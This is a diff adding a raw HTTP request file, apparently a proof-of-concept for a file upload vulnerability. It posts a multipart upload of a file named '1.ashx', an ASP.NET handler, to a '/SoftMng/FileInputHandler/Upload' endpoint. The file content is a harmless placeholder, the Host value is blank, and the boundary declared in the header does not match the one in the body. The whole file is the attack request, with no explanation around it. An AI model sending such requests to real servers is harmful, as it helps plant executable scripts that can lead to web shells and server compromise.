@@ -1,0 +1,10 @@
+POST /SoftMng/FileInputHandler/Upload HTTP/1.1
+Host: 
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryTqkdY1lCvbvpmown
+
+------WebKitFormBoundaryaKljzbg49Mq4ggLz
+Content-Disposition: form-data; name="LoadFile"; filename="1.ashx"
+Content-Type: application/octet-stream
+
+12312
+------WebKitFormBoundaryaKljzbg49Mq4ggLz--
